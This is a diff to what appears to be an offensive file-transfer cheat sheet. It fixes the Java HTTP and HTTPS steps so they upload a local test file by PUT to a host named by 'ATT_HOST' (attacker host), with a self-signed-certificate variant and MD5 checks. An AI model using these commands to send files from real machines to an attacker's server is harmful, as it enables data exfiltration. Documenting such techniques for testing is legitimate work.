@@ -340,14 +340,14 @@ javac HttpPutFileUpload.java
 export ATT_HOST=192.168.5.11;
 export ATT_PORT=80;
 export ATT_PATH=/;
-export RFILE=testfile_200MB;
+export LFILE=testfile_200MB;
 ```
 
-**5. [CLIENT] download file**
+**5. [CLIENT] upload file**
 
 ```
-export URL=http://$ATT_HOST:$ATT_PORT$ATT_PATH$RFILE;
-echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)"; res=$(java HttpPutFileUpload $RFILE $URL;); echo "[*] REMOTE MD5 (SERVER): $res";
+export URL=http://$ATT_HOST:$ATT_PORT$ATT_PATH$LFILE;
+echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)"; res=$(java HttpPutFileUpload $LFILE $URL;); echo "[*] REMOTE MD5 (SERVER): $res";
 ```
 
 **NOTE**: if using HTTPS, replace `http` with `https`
@@ -503,14 +503,14 @@ javac HttpPutFileUploadSelfSignedX509.java
 export ATT_HOST=192.168.5.11;
 export ATT_PORT=443;
 export ATT_PATH=/;
-export RFILE=testfile_200MB;
+export LFILE=testfile_200MB;
 ```
 
-**5. [CLIENT] download file**
+**5. [CLIENT] upload file**
 
 ```
-export URL=https://$ATT_HOST:$ATT_PORT$ATT_PATH$RFILE;
-echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)"; res=$(java HttpPutFileUploadSelfSignedX509 $RFILE $URL;); echo "[*] REMOTE MD5 (SERVER): $res";
+export URL=https://$ATT_HOST:$ATT_PORT$ATT_PATH$LFILE;
+echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)"; res=$(java HttpPutFileUploadSelfSignedX509 $LFILE $URL;); echo "[*] REMOTE MD5 (SERVER): $res";
 ```
 
 ## perl (HTTP; HTTPS)
